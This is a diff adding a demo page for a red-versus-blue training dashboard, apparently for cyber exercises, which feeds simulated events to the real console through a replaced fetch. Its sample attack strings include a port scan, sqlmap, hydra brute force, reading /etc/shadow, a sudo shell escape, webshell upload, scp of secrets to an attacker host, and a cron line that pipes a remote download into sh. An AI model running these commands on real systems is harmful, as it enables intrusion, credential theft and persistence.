+  .t-row.verified-hit { padding: 9px 16px; margin: -3px -8px; border-radius: 8px; box-shadow: 0 0 0 1px #fff6d1, 0 0 10px rgba(255,246,209,0.55); }
+  /* issue #81/#82：紅隊每筆行動獨立判定成功/失敗/未知，不再跟藍隊配對
+     ——右側欄位從「延遲數字」換成這個結果徽章。
+     issue #96 後續：換到 .who-main 裡（跟座位標籤交換位置，見
+     renderRedTimeline()）——.who-main 不像 .t-row-head 有
+     justify-content:space-between，得靠自己的 margin-left:auto 頂到
+     最右邊，跟 .shell-tag 同一招。 */
+  .outcome-badge { margin-left: auto; flex-shrink: 0; font-size: 20px; font-weight: 600; text-align: right; white-space: nowrap; }
+  .outcome-badge.success { color: #37e08a; }
+  .outcome-badge.failed { color: #ff4d5e; }
+  .outcome-badge.unknown { color: var(--color-neutral-500); }
+
+  /* issue #82：桑基圖拿掉了（紅藍隊完全獨立行動，只看「這筆行動成功/
+     失敗」，不再是「有沒有被偵測」）。四欄配置見上方 .battle-grid。 */
+  .shell { display: flex; flex-direction: column; min-height: 0; border-radius: 14px; background: #0d0f19; overflow: hidden; }
+  .shell-head { display: flex; align-items: center; gap: 14px; padding: 11.2px 22.4px; border-bottom: 1px solid; flex-shrink: 0; }
+  .shell-head .dot { width: 10px; height: 10px; border-radius: 50%; }
+  .shell-head .title { font-size: 21px; letter-spacing: 0.1em; }
+  .shell-body { flex: 1; min-height: 0; overflow-y: auto; overflow-x: hidden; padding: 11.2px 22.4px; display: flex; flex-direction: column; gap: 4px; font-family: 'JetBrains Mono', ui-monospace, monospace; font-size: 20px; line-height: 1.3; }
+  .shell-body .line { display: flex; gap: 14px; white-space: nowrap; }
+  .shell-body .time { color: var(--color-neutral-700); }
+  /* 一行放不下就換行，最多兩行——超過才截斷（line-clamp）。.text 自己設
+     white-space:normal 蓋掉從 .line 繼承來的 nowrap（只影響這個元素內部
+     的文字換行，不影響 .line 本身的 flex 排列）。
+     真的問題不是行數不夠，是斷詞方式：overflow-wrap:anywhere 只有在
+     整個詞連自己單獨一行都塞不下時才會斷字，不會為了填滿目前行的剩餘
+     空間去斷詞——所以「chmod 600」後面明明還有空間，
+     "/opt/other-portal/.env" 這種沒有空白的長路徑卻整段跳到下一行，
+     浪費掉第一行剩下的空間，看起來截斷得很早（使用者截圖抓到）。改用
+     word-break:break-all——這個屬性才是「哪裡需要就在哪裡斷」，會把
+     目前行填滿再換行，不會被單一長詞卡住，兩行就能塞下更多內容。 */
+  .shell-body .text {
+    color: #d7dbe8;
+    white-space: normal;
+    word-break: break-all;
+    overflow: hidden;
+    display: -webkit-box;
+    -webkit-box-orient: vertical;
+    -webkit-line-clamp: 2;
+    line-clamp: 2;
+  }
+  .caret { width: 11px; height: 20px; animation: pulse 1.1s steps(1) infinite; }
+
+</style>
+</head>
+<body>
+
+<div class="stage-wrap">
+<div class="stage" id="stage">
+
+  <div class="top-bar">
+    <div class="brand">
+      <span class="dot" style="background:#ff4d5e; box-shadow:0 0 14px rgba(255,77,94,0.55);"></span>
+      <span style="font-size:24px; font-weight:600; letter-spacing:0.08em; color:#ff6b78;">RED</span>
+      <span style="font-size:15px; color:var(--color-neutral-600); letter-spacing:0.2em;">VS</span>
+      <span style="font-size:24px; font-weight:600; letter-spacing:0.08em; color:#62b0ff;">BLUE</span>
+      <span class="dot" style="background:#4da6ff; box-shadow:0 0 14px rgba(77,166,255,0.55);"></span>
+    </div>
+    <!-- issue #81/#82/#83：紅藍隊完全獨立行動，頂列統計改成「這筆紅隊
+         行動成功/失敗/未知」，不再是紅藍配對的偵測/應對比例。藍隊自己
+         的進度另有專屬面板（藍隊整體修補進度），這裡不重複顯示。 -->
+    <div class="stat-row">
+      <div class="stat-tile clickable" id="tile-success" data-metric="success"><span class="label">成功</span><span class="value" id="stat-success" style="color:#37e08a;">—</span></div>
+      <div class="stat-tile clickable" id="tile-failed" data-metric="failed"><span class="label">失敗</span><span class="value" id="stat-failed" style="color:#ff4d5e;">—</span></div>
+      <div class="stat-tile clickable" id="tile-unknown" data-metric="unknown"><span class="label">未知</span><span class="value" id="stat-unknown" style="color:var(--color-neutral-500);">—</span></div>
+      <div class="stat-tile"><span class="label">成功率</span><span class="value" id="stat-success-rate">—</span></div>
+      <!-- issue #95：跟藍隊時間軸「已修復」列同一份資料（buildBlueTimeline()
+           算好的 remediation 列，含合併後的真實指令、座位標籤、登記姓名），
+           不是另外接一條資料源——見 refresh() 裡 lastBlueRemediations 的賦值。 -->
+      <div class="stat-tile clickable" id="tile-blue-fixed" data-metric="blue-fixed"><span class="label">藍隊已修復</span><span class="value" id="stat-blue-fixed" style="color:#62b0ff;">—</span></div>
+      <div style="display:flex; align-items:center; gap:11.2px; font-size:20px; color:var(--color-neutral-400); white-space:nowrap;">
+        <span style="width:10px; height:10px; border-radius:50%; background:var(--color-accent); box-shadow:0 0 14px var(--color-accent); animation:pulse 2.4s ease-in-out infinite;"></span>
+        <span id="stat-updated" style="display:inline-block; width:8ch; font-variant-numeric:tabular-nums; text-align:left;">—</span>
+      </div>
+      <!-- Collector API 位址固定用 defaultApiBase() 自動偵測（跟這頁同一台
+           主機的 :8001），正式部署時 Purple Console 跟 collector 本來就在
+           同網段/同主機，不需要手動輸入位址或按重新連線——8 秒輪詢本身
+           就是自動重試。只留一顆狀態燈給現場人員一眼確認有沒有連上，
+           滑鼠移上去看詳細文字（title），不佔版面。 -->
+      <span class="status" id="status-dot" title="尚未連線"></span>
+    </div>
+  </div>
+
+  <div class="error-banner" id="error-banner" hidden></div>
+  <div class="empty-banner" id="empty-banner" hidden>
+    <span aria-hidden="true">⚠</span>
+    <span>目前沒有紅隊事件（可能是還沒有進行中的演練，或這台 collector 還沒收到資料）。</span>
+  </div>
+
+  <!-- issue #82：紅藍隊完全獨立行動，兩側各自是獨立的紅隊/藍隊時間軸
+       ——不再是配對式的攻防關聯時間軸，桑基圖／FLOW 面板整個拿掉。
+       紅隊攻擊拓樸／藍隊整體修補進度兩塊視覺面板搬到下面 shell-row，
+       見該處註解。 -->
+  <!-- 使用者手繪定案的版面：紅／藍時間軸各自貫穿整個高度（最左/最右
+       欄），中間兩欄各自上下疊「拓樸/分數面板」跟「Shell」。四欄配置
+       跟 slot class 說明見上方 .battle-grid CSS。 -->
+  <div class="battle-grid">
+
+    <div class="panel slot-timeline-red" style="box-shadow:0 0 0 1px #3f2430;">
+      <div class="timeline-head">
+        <span style="width:10px; height:10px; border-radius:50%; background:#ff4d5e; box-shadow:0 0 12px #ff4d5e;"></span>
+        <span class="timeline-title" style="color:#ff8f99;">紅隊時間軸</span>
+        <div class="timeline-legend">
+          <span><span style="width:10px; height:10px; border-radius:50%; background:#37e08a;"></span>成功</span>
+          <span><span style="width:10px; height:10px; border-radius:50%; background:#ff4d5e;"></span>失敗</span>
+          <span><span style="width:10px; height:10px; border-radius:50%; background:var(--color-neutral-500);"></span>未知</span>
+        </div>
+      </div>
+      <div class="timeline-rows" id="red-timeline-rows"></div>
+    </div>
+
+    <div class="panel slot-topology" style="box-shadow:0 0 0 1px #3f2430;">
+      <div class="panel-head">
+        <span class="panel-tag" style="color:#ff8f99;">RED</span>
+        <span class="panel-sub">紅隊攻擊拓樸</span>
+      </div>
+      <div class="panel-empty" id="red-loading">載入中…</div>
+      <div class="panel-empty" id="red-empty" hidden>目前無對局中</div>
+      <!-- issue #96 三版拓樸重做，這次定案：DOM+CSS 3D 軌道視覺化
+           （借 Metis 對外展示片 purple-ops-deck 的原子軌道構圖，只借
+           位置演算法跟視覺概念，不是照抄 canvas 實作，見下面
+           syncOrbit() 的完整說明）。藍球＝真實座位球面分佈、集中成一團；
+           紅點＝紅隊席位分兩層環繞公轉；光束命中代表一筆真實
+           /possible-breaches 事件。球的顏色狀態（健康/外網/內網）是
+           累積的、不會自己退回去，跟 possible_breaches 資料本身的
+           持久性一致——不是打完幾秒後恢復原色的閃光。 -->
+      <div class="breach-view" id="red-breach" hidden>
+        <div class="orbit-hud" id="orbit-hud">
+          <div class="hud-line">
+            <span class="src" id="orbit-hud-src"></span>
+            <span class="arrow">→</span>
+            <span class="target" id="orbit-hud-target"></span>
+          </div>
+          <div class="hud-sub" id="orbit-hud-sub"></div>
+        </div>
+        <div class="scene-wrap">
+          <div class="scene" id="orbit-scene">
+            <div class="nucleus-glow"></div>
+            <div class="sphere" id="orbit-sphere"></div>
+            <div class="ring ring-a"><div class="ring-spin" id="orbit-ring-a"></div></div>
+            <div class="ring ring-b"><div class="ring-spin" id="orbit-ring-b"></div></div>
+          </div>
+        </div>
+      </div>
+      <div class="breach-count-title" id="breach-count-title" hidden><span class="breach-count-dot"></span>紅隊入侵數量</div>
+      <!-- issue #82：總入侵次數（不去重，兩個紅隊都打穿同一台就算兩次，
+           見 refreshBreachPanel 的計數說明）跟外網/內網數字併同一排——
+           三個都是「有沒有真的席位資料就顯示」同一個條件，不用分開兩個
+           容器各自切一次 hidden。 -->
+      <div class="breach-count-line" id="breach-count-line" hidden>
+        <span><span class="breach-count-label">外網</span><span class="breach-count-value" id="breach-count-external">0/0</span></span>
+        <span><span class="breach-count-label">內網</span><span class="breach-count-value" id="breach-count-internal">0/0</span></span>
+        <span><span class="breach-count-label">總入侵次數</span><span class="breach-count-value" id="breach-fallen-count">0</span></span>
+      </div>
+    </div>
+
+    <div class="shell slot-shell-red" style="box-shadow:0 0 0 1px #3f2430;">
+      <div class="shell-head" style="background:#1d1220; border-color:#3f2430;">
+        <span class="dot" style="background:#ff4d5e; box-shadow:0 0 12px #ff4d5e;"></span>
+        <span class="title" style="color:#ff8f99;">RED SHELL</span>
+      </div>
+      <div class="shell-body" id="red-shell"></div>
+    </div>
+
+    <div class="panel slot-blue-score" style="box-shadow:0 0 0 1px #1f3450;">
+      <div class="panel-head">
+        <span class="panel-tag" style="color:#8ec6ff;">BLUE</span>
+        <span class="panel-sub" id="blue-panel-title">藍隊整體修補進度</span>
+      </div>
+      <div class="panel-empty" id="blue-loading">載入中…</div>
+      <div class="panel-empty" id="blue-empty" hidden>目前無對局中</div>
+
+      <div class="blue-progress" id="blue-patch" hidden>
+        <div class="score-block">
+          <div class="score-row"><span class="score-val" id="blue-score">—</span><span class="score-max">/ <span id="blue-score-max">140</span></span></div>
+          <div class="score-track"><div class="score-fill" id="blue-score-fill"></div></div>
+        </div>
+        <div class="cell-grid" id="blue-cells"></div>
+      </div>
+    </div>
+
+    <div class="shell slot-shell-blue" style="box-shadow:0 0 0 1px #1f3450;">
+      <div class="shell-head" style="background:#101c2c; border-color:#1f3450;">
+        <span class="dot" style="background:#4da6ff; box-shadow:0 0 12px #4da6ff;"></span>
+        <span class="title" style="color:#8ec6ff;">BLUE SHELL</span>
+      </div>
+      <div class="shell-body" id="blue-shell"></div>
+    </div>
+
+    <div class="panel slot-timeline-blue" style="box-shadow:0 0 0 1px #1f3450;">
+      <div class="timeline-head">
+        <span style="width:10px; height:10px; border-radius:50%; background:#4da6ff; box-shadow:0 0 12px #4da6ff;"></span>
+        <span class="timeline-title" style="color:#8ec6ff;">藍隊時間軸</span>
+        <div class="timeline-legend">
+          <span><span style="width:10px; height:10px; border-radius:50%; background:#37e08a;"></span>已修復</span>
+          <span><span style="width:10px; height:10px; border-radius:50%; background:#4da6ff;"></span>一般紀錄</span>
+        </div>
+      </div>
+      <div class="timeline-rows" id="blue-timeline-rows"></div>
+    </div>
+  </div>
+
+</div>
+</div>
+
+<script>
+
+// ============================================================================
+// 展示用假資料模擬器（demo.html 專用，不是正式產品邏輯）
+//
+// 這支腳本唯一的工作是攔截 window.fetch，讓下面那份「跟正式 Purple
+// Console 逐字元相同」的 <script> 以為自己真的連上了 collector API——
+// 它完全不知道資料是假的，所以畫面上看到的每一個行為（時間軸、頂列
+// 統計、軌道拓樸球、藍隊修補格子水波、Red/Blue Shell）都是正式產品
+// 真正的渲染/互動邏輯在跑，只有資料來源被換掉。機制不是「看起來很像」，
+// 是完全同一份程式碼。
+//
+// 內部維護一份會隨時間演進的假戰況（紅隊攻擊事件、藍隊回應、疑似突破、
+// 修補進度），每隔幾秒自動生出一筆新事件，讓畫面在整場簡報過程中持續
+// 有東西可以講解，不會停在同一個畫面。
+// ============================================================================
+(function () {
+  "use strict";
+
+  var RED_SEATS = ["red-01", "red-02", "red-03"];
+  var BLUE_SEAT_NOS = ["01", "02", "03", "04", "05"];
+  var NET_X = 42; // 純展示用，湊一個看起來合理的網段數字
+
+  var ROSTER = [
+    { seat_id: "s-red-01", registrant_id: "r1", name: "王小明", team: "red", container: "red-01" },
+    { seat_id: "s-red-02", registrant_id: "r2", name: "陳雅婷", team: "red", container: "red-02" },
+    { seat_id: "s-blue-01", registrant_id: "b1", name: "林俊傑", team: "blue", container: "blue-a-01" },
+    { seat_id: "s-blue-02", registrant_id: "b2", name: "張家瑜", team: "blue", container: "blue-a-02" }
+  ];
+
+  // 跟 detections.py 實際規則對照過的技術樣板——訊息語法盡量貼近真實
+  // 攻擊工具用法，展示時解釋起來才不會失真。
+  var TECHNIQUES = [
+    { technique: "T1595", msg: function (ip) { return "nmap -sS -sV -p- " + ip + "/24"; }, outcome: "success", breach: null },
+    { technique: "T1190", msg: function (ip) { return "sqlmap -u http://" + ip + "/product?id=1 --batch --dbs"; }, outcome: "success", breach: "external" },
+    { technique: "T1110", msg: function () { return "hydra -l admin -P rockyou.txt ssh://" + fakeExternalIp(); }, outcome: "unknown", breach: null },
+    { technique: "T1005", msg: function () { return "cat /etc/shadow"; }, outcome: "random", breach: null },
+    { technique: "T1548", msg: function () { return "sudo vim -c ':!/bin/sh' /etc/hosts"; }, outcome: "success", breach: null },
+    { technique: "T1505", msg: function () { return "curl -F 'file=@shell.php' http://" + fakeExternalIp() + "/upload"; }, outcome: "success", breach: "external" },
+    { technique: "T1021", msg: function () { return "ssh root@" + fakeInternalIp(); }, outcome: "unknown", breach: "internal" },
+    { technique: "T1048", msg: function () { return "scp /tmp/secrets.txt attacker@45.33.1.1:/tmp/"; }, outcome: "success", breach: null },
+    { technique: "T1053", msg: function () { return "echo 'curl http://45.33.1.20/x|sh' >> /opt/scripts/system_backup.sh"; }, outcome: "success", breach: null }
+  ];
+
+  var CHECK_IDS = ["vuln1_env", "vuln2_shadow", "vuln3_sudo", "vuln4_db", "vuln5_cron", "vuln6_webshell", "vuln7_docker"];
+
+  function pad2(n) { return String(n).padStart(2, "0"); }
+  function pick(arr) { return arr[Math.floor(Math.random() * arr.length)]; }
+  function fakeExternalIp() { return "172.30." + NET_X + "." + (2 + Math.floor(Math.random() * 40)); }
+  function fakeInternalIp() { return "172.29." + NET_X + "." + (2 + Math.floor(Math.random() * 40)); }
+  function nowIso() { return new Date().toISOString(); }
+  function uid(prefix) { return prefix + "-" + Math.random().toString(36).slice(2, 10); }
+
+  // ---- 內部狀態（隨時間演進，跟真實 collector 的資料庫扮演同一個角色）----
+  var state = {
+    redEvents: [],       // 給 /events?team=red 用
+    blueEvents: [],      // 給 /events?team=blue 用
+    breaches: [],        // 給 /possible-breaches 用
+    breachKeys: {},       // 防止同一組 (seat,target,layer) 重複插入
+    blueChecks: {}        // seatNo -> { checkId: "pass"|"fail" }
+  };
+  BLUE_SEAT_NOS.forEach(function (no) {
+    var checks = {};
+    CHECK_IDS.forEach(function (id) { checks[id] = "fail"; });
+    state.blueChecks[no] = checks;
+  });
+
+  function pushRedEvent(source, message, actionResult) {
+    var ev = {
+      team: "red", actor: null, source: source, message: message,
+      event_id: uid("evt"), metadata: { source: source, command: message },
+      source_ip: null, event_type: "red.action", destination: null,
+      observed_at: nowIso(), action_result: actionResult == null ? "unknown" : String(actionResult),
+      correlation_id: null, registrant_id: null, registrant_name: null
+    };
+    state.redEvents.push(ev);
+    if (state.redEvents.length > 300) state.redEvents.shift();
+    return ev;
+  }
+
+  function pushBlueEvent(source, message, eventType, metadata) {
+    var ev = {
+      team: "blue", actor: null, source: source, message: message,
+      event_id: uid("evt"), metadata: metadata || { source: source, command: message },
+      source_ip: null, event_type: eventType || "blue.event", destination: null,
+      observed_at: nowIso(), action_result: "unknown",
+      correlation_id: null, registrant_id: null, registrant_name: null
+    };
+    state.blueEvents.push(ev);
+    if (state.blueEvents.length > 300) state.blueEvents.shift();
+    return ev;
+  }
+
+  function pushBreach(seat, targetHost, layer) {
+    var key = seat + "|" + targetHost + "|" + layer;
+    if (state.breachKeys[key]) return;
+    state.breachKeys[key] = true;
+    state.breaches.push({ seat: seat, target_host: targetHost, layer: layer, observed_at: nowIso() });
+  }
+
+  // 連線橫幅——真實環境裡每個座位一開始都會有這行，藍隊時間軸/軌道球數
+  // 判斷都要看得到它，展示才會忠實反映真正的機制（見 isConnectionBanner
+  // 在正式程式碼裡的用途）。每個座位只補一次。
+  var connected = {};
+  function ensureConnected(team, source) {
+    if (connected[source]) return;
+    connected[source] = true;
+    var line = 'Script started on ' + nowIso() + ' [COMMAND="docker exec -it ' + source + ' bash"]';
+    if (team === "red") pushRedEvent(source, line, "0");
+    else pushBlueEvent(source, line);
+  }
+
+  // ---- 情境產生器：每隔幾秒隨機演一次紅隊行動，偶爾穿插藍隊回應 ------
+  function simulateRedAction() {
+    var seat = pick(RED_SEATS);
+    ensureConnected("red", seat);
+    var tmpl = pick(TECHNIQUES);
+    var targetNo = pick(BLUE_SEAT_NOS);
+    var externalIp = "172.30." + NET_X + "." + (2 + parseInt(targetNo, 10) * 8);
+    var internalIp = "172.29." + NET_X + "." + (3 + parseInt(targetNo, 10) * 8);
+    var message = tmpl.technique === "T1595" ? tmpl.msg("172.30." + NET_X + ".0")
+      : tmpl.technique === "T1021" ? "ssh root@" + internalIp
+      : tmpl.technique === "T1190" || tmpl.technique === "T1505" ? tmpl.msg(externalIp)
+      : tmpl.msg();
+
+    var outcome = tmpl.outcome;
+    var actionResult = outcome === "success" ? "0" : outcome === "unknown" ? "unknown" : (Math.random() < 0.5 ? "0" : "1");
+    if (outcome === "random") actionResult = Math.random() < 0.6 ? "0" : "1";
+
+    // T1110（暴力破解）門檻要窗內 >1 次才算命中，補打第二次讓它在時間軸
+    // 上正確出現，貼近真實 evaluate_detections() 的行為。
+    if (tmpl.technique === "T1110") {
+      pushRedEvent(seat, message, actionResult);
+    }
+    pushRedEvent(seat, message, actionResult);
+
+    if (tmpl.breach) {
+      var targetHost = (tmpl.breach === "internal" ? "blue-b-" : "blue-a-") + targetNo;
+      pushBreach(seat, targetHost, tmpl.breach);
+    }
+  }
+
+  function simulateBlueResponse() {
+    var no = pick(BLUE_SEAT_NOS);
+    ensureConnected("blue", "blue-a-" + no);
+    var checks = state.blueChecks[no];
+    var pending = CHECK_IDS.filter(function (id) { return checks[id] === "fail"; });
+    if (pending.length === 0) {
+      pushBlueEvent("blue-a-" + no, "systemctl status nginx");
+      return;
+    }
+    var checkId = pick(pending);
+    checks[checkId] = "pass";
+    var label = { vuln1_env: ".env 權限修復", vuln2_shadow: "/etc/shadow 權限修復", vuln3_sudo: "sudoers 提權漏洞修復",
+      vuln4_db: "DB 內網憑證清除", vuln5_cron: "cron 腳本權限修復", vuln6_webshell: "webshell 後門封鎖", vuln7_docker: "docker socket 逃逸修復" }[checkId];
+    var fixCmd = { vuln1_env: "chmod 600 /opt/portal/.env", vuln2_shadow: "chmod 640 /etc/shadow", vuln3_sudo: "visudo -c",
+      vuln4_db: "DELETE FROM internal_hosts", vuln5_cron: "chmod 700 /opt/scripts/system_backup.sh",
+      vuln6_webshell: "iptables -A INPUT -p tcp --dport 80 -j DROP", vuln7_docker: "rm /var/run/docker.sock" }[checkId];
+    pushBlueEvent("blue-a-" + no, fixCmd);
+    pushBlueEvent("blue-a-" + no, "checker.py: " + label + " 已修復", "blue.remediation", { check_id: checkId });
+  }
+
+  // 開場先鋪好一批底，畫面一打開就有東西可以看＋講解，不用等——
+  // 之後刻意放得很慢（不是每隔幾秒就跳新事件），只是偶爾補一筆維持
+  // 畫面還「活著」的感覺，不用一直有攻擊/修補動作在跑。
+  simulateRedAction();
+  simulateRedAction();
+  simulateRedAction();
+  simulateBlueResponse();
+  simulateBlueResponse();
+
+  setInterval(simulateRedAction, 60000 + Math.random() * 30000);
+  setInterval(simulateBlueResponse, 90000 + Math.random() * 60000);
+
+  // ---- /analysis 的 outcomes 判定，照抄 analysis.py 的邏輯精神（不用
+  // checker.py 對照，一律看 action_result，跟大多數規則走的路徑一致）--
+  function classifyOutcome(actionResult) {
+    if (!actionResult || actionResult === "unknown") return { status: "unknown", basis: "none" };
+    var code = parseInt(actionResult, 10);
+    if (isNaN(code)) return { status: "unknown", basis: "none" };
+    return { status: code === 0 ? "success" : "failed", basis: "exit_code" };
+  }
+
+  function techniqueOf(message) {
+    for (var i = 0; i < TECHNIQUES.length; i++) {
+      // 粗略比對——demo 資料本來就是用這幾個樣板產生的，不需要真的重新
+      // 跑一次 detections.py 規則引擎。
+      var t = TECHNIQUES[i];
+      if (message.indexOf("nmap") !== -1 && t.technique === "T1595") return t.technique;
+      if (message.indexOf("sqlmap") !== -1 && t.technique === "T1190") return t.technique;
+      if (message.indexOf("hydra") !== -1 && t.technique === "T1110") return t.technique;
+      if (message.indexOf("/etc/shadow") !== -1 && t.technique === "T1005") return t.technique;
+      if (message.indexOf("sudo vim") !== -1 && t.technique === "T1548") return t.technique;
+      if (message.indexOf("shell.php") !== -1 && t.technique === "T1505") return t.technique;
+      if (/^ssh root@172\.29\./.test(message) && t.technique === "T1021") return t.technique;
+      if (message.indexOf("scp ") !== -1 && t.technique === "T1048") return t.technique;
+      if (message.indexOf("system_backup.sh") !== -1 && t.technique === "T1053") return t.technique;
+    }
+    return null;
+  }
+
+  function buildAnalysis() {
+    var outcomes = [];
+    var successes = 0, failures = 0, unknown = 0;
+    state.redEvents.forEach(function (ev) {
+      if (/^Script (started|done) on /.test(ev.message)) return; // 連線橫幅不算一筆紅隊行動
+      var technique = techniqueOf(ev.message);
+      var oc = classifyOutcome(ev.action_result);
+      if (oc.status === "success") successes++;
+      else if (oc.status === "failed") failures++;
+      else unknown++;
+      outcomes.push({
+        red: ev, status: oc.status, basis: oc.basis,
+        rule_id: technique ? technique.toLowerCase() + "-target" : null,
+        technique: technique, severity: technique ? "medium" : null
+      });
+    });
+    return {
+      red_actions: outcomes.length, successes: successes, failures: failures, unknown: unknown,
+      success_rate: (successes + failures) ? successes / (successes + failures) : null,
+      outcomes: outcomes
+    };
+  }
+
+  function buildBlueScores() {
+    return BLUE_SEAT_NOS.map(function (no) {
+      var checks = state.blueChecks[no];
+      var checkList = CHECK_IDS.map(function (id) { return { id: id, status: checks[id] }; });
+      var passCount = checkList.filter(function (c) { return c.status === "pass"; }).length;
+      return { target: "blue-a-" + no, total_score: passCount * 20, max_score: 140, checks: checkList };
+    });
+  }
+
+  // ---- fetch 攔截：路徑比對，回傳假 Response ----------------------------
+  function json(body) {
+    return Promise.resolve(new Response(JSON.stringify(body), { status: 200, headers: { "Content-Type": "application/json" } }));
+  }
+
+  window.fetch = function (url) {
+    var path = String(url).replace(/^https?:\/\/[^/]+/, "");
+    if (path.indexOf("/analysis") === 0) return json(buildAnalysis());
+    if (path.indexOf("/events?team=red") === 0) return json(state.redEvents);
+    if (path.indexOf("/events?team=blue") === 0) return json(state.blueEvents);
+    if (path.indexOf("/possible-breaches") === 0) return json(state.breaches);
+    if (path.indexOf("/red-seats") === 0) return json(RED_SEATS);
+    if (path.indexOf("/blue-seats") === 0) {
+      var seats = [];
+      BLUE_SEAT_NOS.forEach(function (no) { seats.push("blue-a-" + no, "blue-b-" + no); });
+      return json(seats);
+    }
+    if (path.indexOf("/blue-scores") === 0) return json(buildBlueScores());
+    if (path.indexOf("/roster") === 0) return json(ROSTER);
+    return json([]);
+  };
+})();
+
+</script>
+<script>
+(function () {
+  var POLL_MS = 3000;
+  // 靶機淪陷數方塊網格——左邊紅隊攻擊來源、右邊靶機，都匿名、不對應特定
+  // 座位/身分，純粹是「打穿了幾台」的視覺化，真資料見 renderBreachPanel
+  // （issue #21 疑似突破偵測）。
+  // 沒有任何 destination 資訊時的保底格數（見 renderBreachPanel）——
+  // adapters 目前是「假設欄位名」，實際場次如果都抓不到 destination，
+  // 至少讓面板看起來不是空的，不代表真實數字。
+  var BREACH_GRID_FALLBACK = 6;
+
+  var statusDot = document.getElementById("status-dot");
+  var errorBanner = document.getElementById("error-banner");
+  var emptyBanner = document.getElementById("empty-banner");
+
+  function el(tag, cls, html) {
+    var n = document.createElement(tag);
+    if (cls) n.className = cls;
+    if (html !== undefined) n.innerHTML = html;
+    return n;
+  }
+
+  // Purple Console 跟 collector 正式部署時本來就在同一台主機/同網段，
+  // 固定用目前頁面的 hostname 接 :8001，不需要使用者手動輸入或覆寫。
+  function defaultApiBase() {
+    var host = window.location.hostname || "localhost";
+    return "http://" + host + ":8001";
+  }
+
+  var apiBase = defaultApiBase();
+
+  function fmtTime(iso) {
+    if (!iso) return "—";
+    var d = new Date(iso);
+    if (isNaN(d.getTime())) return String(iso).slice(11, 19) || "—";
+    return d.toLocaleTimeString("zh-TW", { hour12: false });
+  }
+
+  // technique 是 MITRE ATT&CK 編號（如 T1190），觀眾看不懂代表什麼，這裡
+  // 對照翻成中文短稱——只收錄 detections.py 目前 18 條規則會用到的編號，
+  // 沒對照到才顯示原始編號（正常情況不會發生，只是防呆）。
+  var TECHNIQUE_LABELS = {
+    "T1190": "SQL 注入",
+    "T1110": "密碼暴力破解",
+    "T1505": "Webshell 上傳",
+    "T1548": "權限提升",
+    "T1552": "憑證外洩",
+    "T1059": "指令注入",
+    "T1053": "排程持久化",
+    "T1087": "帳號列舉",
+    "T1005": "敏感檔案存取",
+    "T1595": "埠掃描",
+    "T1021": "橫向移動",
+    "T1048": "資料外洩",
+    "T1611": "容器逃逸"
+  };
+
+  // event_type 的中文對照——藍隊實際來源是 seat_log_receiver.py（cmdlog，
+  // 一律 blue.event）跟 blue_score_receiver.py（checker.py 驗證過的修補，
+  // blue.remediation，藍隊時間軸上不用這個字典顯示，見 buildBlueTimeline()
+  // 的「已修復」文字）。blue.log／blue.alert 是舊版
+  // syslog_receiver.py／forward-blue-authlog.sh 留下的字典項，那兩個來源
+  // 都已經拿掉，保留字典項只是防萬一舊資料還在。red.action 是紅隊沒命中
+  // 規則時的預設值。沒對照到就顯示原始字串。
+  var EVENT_TYPE_LABELS = {
+    "blue.alert": "已標記告警",
+    "blue.log": "一般紀錄",
+    "blue.event": "藍隊事件",
+    "red.action": "紅隊行動"
+  };
+
+  // 只顯示類型，不顯示完整訊息內容。紅隊優先用 technique 翻譯後的中文
+  // 短稱；沒命中規則、或藍隊事件本來就沒有 technique 概念時，退回
+  // event_type（一樣翻中文）。
+  function typeLabel(event, technique) {
+    if (!event) return null;
+    if (technique) return TECHNIQUE_LABELS[technique] || technique;
+    var type = event.event_type;
+    return (type && EVENT_TYPE_LABELS[type]) || type || "(unclassified)";
+  }
+
+  // 刻意不拿「規則有沒有命中」當雜訊判斷條件——規則集不是攻擊手法全集，
+  // 沒被涵蓋到的真實攻擊會被誤殺，時間軸要讓這種落差露出來（見「未知」
+  // 徽章），不能反過來藏。這裡只加強雜訊判斷本身：沒有空白、長度很短、
+  // 又不在常見單字指令白名單裡的字串（asdf／qwe 這種隨手打的短亂碼）
+  // 一律當雜訊——有代價的推斷（可能誤殺白名單沒收錄到的真實短指令），
+  // 是接受的取捨。跟 seat_log_receiver.py 的 is_noise() 不是同一支（那支
+  // 是伺服器端另一層，這支純粹是顯示層，資料庫繼續完整存）。
+  var KNOWN_SHORT_COMMANDS = new Set([
+    "whoami", "pwd", "ls", "id", "hostname", "uname", "ifconfig", "ip",
+    "ps", "who", "w", "date", "env", "history", "clear", "exit", "su",
+    "sudo", "top", "netstat", "arp", "route", "mount", "df", "free",
+    "uptime", "last", "groups", "passwd", "nc", "git", "bash", "sh",
+    // python／perl 單獨打（不帶參數）會直接進互動直譯器，是常見的權限
+    // 提升逃殼手法起手式（GTFOBins）——後面真正逃殼那句指令有內容/空白，
+    // 本來就不會被這個過濾條件擋到，這兩個只是保險多收一下起手式。
+    "python", "perl"
+  ]);
+  var SHORT_NOISE_MAX_LEN = 6;
+
+  function isNoiseMessage(message) {
+    if (!message) return true;
+    if (/^[0-9]+$/.test(message)) return true;
+    var noSpace = message.replace(/ /g, String.fromCharCode());
+    if (noSpace.length >= 3 && new Set(noSpace.split(String.fromCharCode())).size === 1) return true;
+    if (!/\s/.test(message) && message.length <= SHORT_NOISE_MAX_LEN && !KNOWN_SHORT_COMMANDS.has(message.toLowerCase())) {
+      return true;
+    }
+    return false;
+  }
+
+  // 短時間窗突發合併：同一來源在很短時間內連續吐出多筆，多半是同一次
+  // 編輯動作被 cmdlog.sh 誤切成好幾行（CR 在真的按 Enter 之前就被送出），
+  // 不是真的連打好幾個指令——同一來源、間隔 < BURST_WINDOW_MS 的一串
+  // 事件，只留時間最新的那一筆（假設最後一筆才是編輯完成的版本）。
+  // 3 秒是刻意的取捨：拉長雖然能接住更多被切碎的編輯片段，但也更容易把
+  // 使用者真的快速連打的不同指令誤合併成一筆，兩種代價換過，目前選較短
+  // 的窗口。根因（cmdlog.sh 的 CR 誤判）不在這裡解，另外追蹤（issue #39）。
+  var BURST_WINDOW_MS = 3000;
+
+  // 短時間窗突發合併——原本是紅藍配對版本（同一筆 red 有沒有跟後面同
+  // 來源的事件間隔太近），issue #82 拆成獨立紅／藍時間軸後，兩邊各自
+  // 要合併自己的資料，改成通用版本：呼叫端給「這筆的來源」「這筆的
+  // 時間」兩個存取函式，不綁定特定的資料形狀（紅隊 outcome 列跟藍隊
+  // event 列的欄位長得不一樣）。判斷邏輯本身沒有變。
+  function collapseBurstsBySource(items, sourceOf, timeOf) {
+    var sorted = items.slice().sort(function (a, b) {
